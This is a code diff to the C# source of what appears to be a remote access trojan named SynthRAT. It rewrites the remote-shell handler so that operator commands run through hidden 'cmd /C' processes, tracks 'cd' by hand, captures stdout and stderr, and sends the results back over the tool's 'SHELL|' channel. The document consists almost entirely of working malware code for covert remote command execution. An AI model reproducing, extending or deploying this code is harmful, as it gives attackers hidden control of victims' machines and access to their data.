@@ -198,110 +198,117 @@ namespace SynthRAT
             }
         }
 
-        private async Task HandleShellAsync(string command)
+       // The shell uses per-command cmd /C — no persistent shell.
+// cd is tracked manually in _shellWorkingDir.
+
+private async Task HandleShellAsync(string command)
+{
+    if (string.IsNullOrWhiteSpace(command))
+    {
+        await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
+        return;
+    }
+
+    try
+    {
+        var cmd = command.Trim();
+
+        // ── Built-in: cd ──────────────────────────────────────────────
+        if (cmd.StartsWith("cd", StringComparison.OrdinalIgnoreCase) &&
+            cmd.Length > 2 &&
+            (char.IsWhiteSpace(cmd[2]) || cmd[2] == '.' || cmd[2] == '/'))
         {
-            if (string.IsNullOrWhiteSpace(command))
+            var target = cmd.Substring(2).Trim().Trim('"');
+            if (target.StartsWith("/d ", StringComparison.OrdinalIgnoreCase))
+                target = target.Substring(3).Trim().Trim('"');
+
+            var current = string.IsNullOrEmpty(_shellWorkingDir)
+                ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
+                : _shellWorkingDir;
+
+            string newDir;
+            if (Path.IsPathRooted(target))
+                newDir = target;
+            else
+                newDir = Path.GetFullPath(Path.Combine(current, target));
+
+            if (Directory.Exists(newDir))
             {
-                await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
-                return;
+                _shellWorkingDir = newDir;
+                await SendAsync($"SHELL|{{\"success\":true,\"output\":\"\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
             }
-
-            try
+            else
             {
-                EnsureShellProcess();
+                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"Directory not found: {Escape(target)}\"}}");
             }
-            catch (Exception e)
-            {
-                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
-                return;
-            }
-
-            long cmdId;
-            lock (_shellLock)
-            {
-                _shellCmdCounter++;
-                cmdId = _shellCmdCounter;
-            }
-            var marker = $"__SYNTHRAT_END_{cmdId}__";
-
-            try
-            {
-                var shell = _shellProcess!;
-
-                // Merge stderr into stdout so a single read loop captures everything.
-                // This also avoids needing a separate stderr reader, which would
-                // block on Peek() when there's no output.
-                shell.StandardInput.WriteLine(command + " 2>&1");
-                shell.StandardInput.WriteLine($"echo {marker}");
-                shell.StandardInput.Flush();
-
-                var stdout = new StringBuilder();
-
-                // Read stdout on a background task, bounded by a 30s timeout.
-                var readTask = Task.Run(() =>
-                {
-                    while (true)
-                    {
-                        string? line;
-                        try { line = shell.StandardOutput.ReadLine(); }
-                        catch { break; }
-                        if (line == null) break;
-                        if (line.Trim() == marker) break;
-                        stdout.AppendLine(line);
-                    }
-                });
-
-                var completed = await Task.WhenAny(readTask, Task.Delay(30_000));
-                if (completed != readTask)
-                {
-                    // Long-running command — return what we have so far.
-                    stdout.AppendLine("[command timed out after 30s]");
-                }
-
-                var combined = stdout.ToString();
-                if (combined.EndsWith("\r\n")) combined = combined[..^2];
-                else if (combined.EndsWith("\n")) combined = combined[..^1];
-
-                // Special handling: `cd` changes _shellWorkingDir
-                if (command.TrimStart().StartsWith("cd", StringComparison.OrdinalIgnoreCase))
-                {
-                    try
-                    {
-                        var cwdMarker = $"{marker}_DIR";
-                        shell.StandardInput.WriteLine("cd");
-                        shell.StandardInput.WriteLine($"echo {cwdMarker}");
-                        shell.StandardInput.Flush();
-                        while (true)
-                        {
-                            var line = shell.StandardOutput.ReadLine();
-                            if (line == null) break;
-                            if (line.Trim() == cwdMarker) break;
-                            if (!string.IsNullOrWhiteSpace(line))
-                                _shellWorkingDir = line.Trim();
-                        }
-                    }
-                    catch { }
-                }
-
-                await SendAsync(
-                    $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
-            }
-            catch (Exception e)
-            {
-                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
-            }
+            return;
         }
 
-        private void ShellKill()
+        // ── All other commands: cmd /C <cmd> ──────────────────────────
+        var workingDir = string.IsNullOrEmpty(_shellWorkingDir)
+            ? Environment.GetFolderPath(Environment.SpecialFolder.UserProfile)
+            : _shellWorkingDir;
+
+        var psi = new System.Diagnostics.ProcessStartInfo
         {
-            lock (_shellLock)
-            {
-                try { _shellProcess?.Kill(); } catch { }
-                try { _shellProcess?.Dispose(); } catch { }
-                _shellProcess = null;
-                _shellWorkingDir = "";
-            }
+            FileName = "cmd.exe",
+            Arguments = "/C " + cmd,
+            WorkingDirectory = workingDir,
+            RedirectStandardOutput = true,
+            RedirectStandardError = true,
+            UseShellExecute = false,
+            CreateNoWindow = true,
+            StandardOutputEncoding = Encoding.UTF8,
+            StandardErrorEncoding = Encoding.UTF8,
+        };
+
+        using var p = System.Diagnostics.Process.Start(psi)
+            ?? throw new Exception("Failed to start cmd.exe");
+
+        var output = new StringBuilder();
+        var errOutput = new StringBuilder();
+
+        var outTask = Task.Run(() =>
+        {
+            string? line;
+            while ((line = p.StandardOutput.ReadLine()) != null)
+                output.AppendLine(line);
+        });
+        var errTask = Task.Run(() =>
+        {
+            string? line;
+            while ((line = p.StandardError.ReadLine()) != null)
+                errOutput.AppendLine(line);
+        });
+
+        var all = Task.WhenAll(outTask, errTask);
+        var finished = await Task.WhenAny(all, Task.Delay(30_000));
+
+        if (finished != all)
+        {
+            try { p.Kill(true); } catch { }
+            output.AppendLine("[command timed out after 30s]");
         }
+
+        var combined = output.ToString();
+        if (errOutput.Length > 0) combined += errOutput.ToString();
+        if (combined.EndsWith("\r\n")) combined = combined[..^2];
+        else if (combined.EndsWith("\n")) combined = combined[..^1];
+
+        await SendAsync(
+            $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
+    }
+    catch (Exception e)
+    {
+        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+    }
+}
+
+private void ShellKill()
+{
+    // No persistent process to kill — just reset the working dir
+    _shellWorkingDir = "";
+}
 
         private static string Escape(string s) =>
             s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\r", "").Replace("\n", "\\n");
